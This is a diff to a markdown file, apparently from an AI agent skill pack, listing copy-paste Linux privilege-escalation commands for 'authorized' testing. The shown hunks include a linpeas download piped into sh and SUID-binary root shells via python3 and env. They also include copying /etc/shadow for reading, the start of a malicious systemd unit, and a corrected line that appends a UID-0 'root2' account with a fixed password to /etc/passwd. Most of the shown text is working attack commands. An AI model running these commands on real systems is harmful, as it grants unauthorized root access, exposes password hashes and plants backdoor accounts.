@@ -1,6 +1,6 @@
 # Linux Privesc Command Arsenal — `godmode-linux-privesc`
 
-Exhaustive, copy-paste command set for authorized local privilege escalation on Linux/Unix. Pick by the primitive you found during enumeration; each block notes when/why it works and what it leaves behind. `SKILL.md` carries the curated subset and the decision tree — this file is the long tail. **Verify every kernel CVE against the distro security tracker before firing; prefer config-based paths on production.**
+Full copy-paste command set for authorized local privilege escalation on Linux/Unix. Pick by the primitive you found during enumeration; each block notes when/why it works and what it leaves behind. `SKILL.md` carries the curated subset and the decision tree — this file is the long tail. **Verify every kernel CVE against the distro security tracker before firing; prefer config-based paths on production.**
 
 Legend: `$ATTACKER` = your host/IP; replace paths/names as noted. `-p` on a shell preserves euid after a SUID exec.
 
@@ -28,7 +28,7 @@ echo "$PATH"; env                                  # PATH hijack + env secrets
 
 # automated (louder — drops a script / high syscall volume)
 curl -fsSL https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
-./linpeas.sh -o SysI,Devs,AvaSoft,ProCronSrvcsTmrsSocks,Interesting   # targeted sections
+./linpeas.sh -o system_information,procs_crons_timers_srvcs_sockets,software_information,interesting_files   # targeted sections
 ./LinEnum.sh -t ; ./lse.sh -l1 -i                  # alternatives if linpeas flagged
 ./linux-exploit-suggester.sh                       # kernel CVE hints — VERIFY before running
 
@@ -102,7 +102,7 @@ find / -perm -4000 -type f 2>/dev/null; find / -perm -6000 -type f 2>/dev/null
 ./python3 -c 'import os; os.setuid(0); os.system("/bin/sh")'      # only if binary keeps setuid
 ./env /bin/sh -p
 ./cp --no-preserve=all /etc/shadow /tmp/sh ; ./cat /tmp/sh        # SUID cp/cat → read/write any file
-printf 'root2:$(openssl passwd -1 pass):0:0::/root:/bin/bash\n' | ./tee -a /etc/passwd  # SUID tee
+H=$(openssl passwd -1 -salt xx 'LabPass123'); printf 'root2:%s:0:0::/root:/bin/bash\n' "$H" | ./tee -a /etc/passwd  # SUID tee: compute hash FIRST ($() will not expand inside single quotes)
 ./systemctl                                        # SUID systemctl → malicious unit (below)
 # SUID systemctl → run as root:
 cat >/tmp/r.service <<'EOF'
